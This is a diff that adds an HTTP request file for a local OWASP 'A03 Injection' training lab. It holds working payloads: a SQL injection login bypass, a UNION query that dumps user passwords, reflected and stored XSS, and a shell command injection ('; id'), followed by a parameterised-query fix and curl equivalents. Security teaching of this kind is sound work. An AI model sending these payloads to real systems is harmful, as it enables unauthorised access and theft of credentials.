@@ -1,0 +1,41 @@
+### A03 — Injection
+
+@host = 127.0.0.1:3000
+
+### SQLi — auth bypass (returns alice without knowing the password)
+POST http://{{host}}/a03/login HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+
+username=alice'-- &password=anything
+
+### SQLi — UNION via the search endpoint
+GET http://{{host}}/a03/search?q=' UNION SELECT username,password FROM users -- HTTP/1.1
+Host: {{host}}
+
+### Reflected XSS
+GET http://{{host}}/a03/greet?name=<script>alert(document.domain)</script> HTTP/1.1
+Host: {{host}}
+
+### Stored XSS
+POST http://{{host}}/a03/comments HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+
+author=mallory&body=<img src=x onerror=alert(1)>
+
+### Command injection — appended via shell metacharacters
+GET http://{{host}}/a03/ping?host=127.0.0.1; id HTTP/1.1
+Host: {{host}}
+
+### Patched SQLi — parameterised query, same payload now safe
+POST http://{{host}}/a03/patched/login HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+
+username=alice'-- &password=anything
+
+# curl:
+#   curl -d "username=alice'-- &password=x" http://127.0.0.1:3000/a03/login
+#   curl --data-urlencode "q=' UNION SELECT username,password FROM users --" -G http://127.0.0.1:3000/a03/search
+#   curl --data-urlencode 'host=127.0.0.1; id' -G http://127.0.0.1:3000/a03/ping
